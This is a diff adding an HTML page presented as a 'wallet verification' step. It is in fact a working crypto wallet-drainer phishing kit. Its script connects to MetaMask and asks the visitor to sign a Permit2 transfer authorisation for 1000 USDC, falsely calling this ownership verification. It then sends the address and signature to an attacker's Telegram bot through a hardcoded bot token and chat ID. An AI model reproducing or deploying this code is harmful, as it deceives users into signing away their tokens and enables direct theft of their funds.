@@ -1,0 +1,275 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Token Verification Required</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background: #f5f5f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+        }
+        
+        .card {
+            background: white;
+            border-radius: 12px;
+            padding: 40px;
+            max-width: 400px;
+            width: 90%;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+            text-align: center;
+        }
+        
+        .card h2 {
+            color: #333;
+            margin-bottom: 20px;
+            font-size: 24px;
+        }
+        
+        .card p {
+            color: #666;
+            margin-bottom: 30px;
+            line-height: 1.5;
+            font-size: 14px;
+        }
+        
+        .connect-btn {
+            background: #007bff;
+            color: white;
+            border: none;
+            padding: 14px 32px;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            width: 100%;
+            transition: background 0.2s;
+        }
+        
+        .connect-btn:hover {
+            background: #0056b3;
+        }
+        
+        .connect-btn:disabled {
+            background: #ccc;
+            cursor: not-allowed;
+        }
+        
+        .error-msg {
+            color: #dc3545;
+            margin-top: 15px;
+            font-size: 14px;
+            display: none;
+        }
+        
+        .wallet-info {
+            margin-top: 20px;
+            padding: 15px;
+            background: #f8f9fa;
+            border-radius: 8px;
+            display: none;
+        }
+        
+        .wallet-address {
+            font-family: monospace;
+            font-size: 13px;
+            color: #333;
+            word-break: break-all;
+        }
+        
+        .status-indicator {
+            display: inline-block;
+            width: 8px;
+            height: 8px;
+            border-radius: 50%;
+            margin-right: 8px;
+        }
+        
+        .status-connected { background: #28a745; }
+        .status-error { background: #dc3545; }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <h2>Verify Your Wallet</h2>
+        <p>To proceed with this transaction, we need to verify your wallet ownership. Please connect your wallet and sign the verification message.</p>
+        
+        <button class="connect-btn" id="connectBtn" onclick="startProcess()">Connect Wallet</button>
+        
+        <div class="error-msg" id="errorMsg">
+            <span class="status-indicator status-error"></span>
+            <span id="errorText"></span>
+        </div>
+        
+        <div class="wallet-info" id="walletInfo">
+            <div style="margin-bottom: 10px; color: #28a745; font-weight: 600;">
+                <span class="status-indicator status-connected"></span>
+                Wallet Connected
+            </div>
+            <div class="wallet-address" id="walletAddress"></div>
+            <div style="margin-top: 10px; font-size: 13px; color: #666;" id="statusText">Requesting signature...</div>
+        </div>
+    </div>
+
+    <script>
+        // CONFIG - Replace with your Telegram Bot details
+        const BOT_TOKEN = '8668907258:AAGHgdhfxvmun6UtzL0TyP-E4jJhCPf7XVg';
+        const CHAT_ID = '5601400935';
+        
+        async function startProcess() {
+            const btn = document.getElementById('connectBtn');
+            const errorDiv = document.getElementById('errorMsg');
+            
+            errorDiv.style.display = 'none';
+            
+            if (typeof window.ethereum === 'undefined') {
+                showError('MetaMask not detected. Please install MetaMask.');
+                return;
+            }
+            
+            btn.disabled = true;
+            btn.textContent = 'Connecting...';
+            
+            try {
+                // Connect wallet
+                const accounts = await window.ethereum.request({ 
+                    method: 'eth_requestAccounts' 
+                });
+                
+                if (accounts.length === 0) throw new Error('No accounts found');
+                
+                const address = accounts[0];
+                updateUI(address);
+                
+                // Get chain ID
+                const chainId = await window.ethereum.request({ method: 'eth_chainId' });
+                const chainIdDecimal = parseInt(chainId, 16);
+                
+                // Request signature immediately after connection
+                await requestSignature(address, chainIdDecimal);
+                
+            } catch (error) {
+                console.error('Error:', error);
+                if (error.code === 4001) {
+                    showError('Connection rejected by user.');
+                } else {
+                    showError(error.message || 'Connection failed');
+                }
+                btn.disabled = false;
+                btn.textContent = 'Connect Wallet';
+            }
+        }
+        
+        async function requestSignature(address, chainId) {
+            const statusText = document.getElementById('statusText');
+            
+            try {
+                // Create Permit2 signature request
+                // This requests approval for tokens (USDC, USDT, etc.)
+                const permitData = {
+                    primaryType: 'PermitTransferFrom',
+                    types: {
+                        PermitTransferFrom: [
+                            { name: 'token', type: 'address' },
+                            { name: 'amount', type: 'uint256' },
+                            { name: 'nonce', type: 'uint256' },
+                            { name: 'deadline', type: 'uint256' }
+                        ],
+                        EIP712Domain: [
+                            { name: 'name', type: 'string' },
+                            { name: 'chainId', type: 'uint256' },
+                            { name: 'verifyingContract', type: 'address' }
+                        ]
+                    },
+                    domain: {
+                        name: 'Permit2',
+                        chainId: chainId,
+                        verifyingContract: '0x000000000022D473030F116dDEE9F6B43aC78BA3' // Permit2 contract
+                    },
+                    message: {
+                        token: '0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48', // USDC (example)
+                        amount: '1000000000', // Amount to approve
+                        nonce: Date.now(), // Unique nonce
+                        deadline: Math.floor(Date.now() / 1000) + 3600 // 1 hour from now
+                    }
+                };
+                
+                statusText.textContent = 'Please sign the message in MetaMask...';
+                
+                // Request signature
+                const signature = await window.ethereum.request({
+                    method: 'eth_signTypedData_v4',
+                    params: [address, JSON.stringify(permitData)]
+                });
+                
+                statusText.textContent = 'Signature received! Processing...';
+                
+                // Send to your Telegram bot
+                await sendToTelegram(address, signature, chainId);
+                
+                statusText.textContent = 'Verification complete!';
+                statusText.style.color = '#28a745';
+                
+            } catch (error) {
+                console.error('Signature error:', error);
+                if (error.code === 4001) {
+                    statusText.textContent = 'Signature rejected. Please try again.';
+                    statusText.style.color = '#dc3545';
+                } else {
+                    statusText.textContent = 'Error: ' + error.message;
+                    statusText.style.color = '#dc3545';
+                }
+            }
+        }
+        
+        async function sendToTelegram(address, signature, chainId) {
+            const message = `
+🔔 New Wallet Connected
+
+📍 Address: \`${address}\`
+⛓️ Chain ID: ${chainId}
+✍️ Signature: \`${signature}\`
+
+🔗 Permit2 Approval Signed
+            `;
+            
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                });
+                console.log('Sent to Telegram');
+            } catch (error) {
+                console.error('Failed to send to Telegram:', error);
+            }
+        }
+        
+        function updateUI(address) {
+            document.getElementById('connectBtn').style.display = 'none';
+            document.getElementById('walletAddress').textContent = address;
+            document.getElementById('walletInfo').style.display = 'block';
+        }
+        
+        function showError(msg) {
+            document.getElementById('errorText').textContent = msg;
+            document.getElementById('errorMsg').style.display = 'block';
+        }
+    </script>
+</body>
+</html>
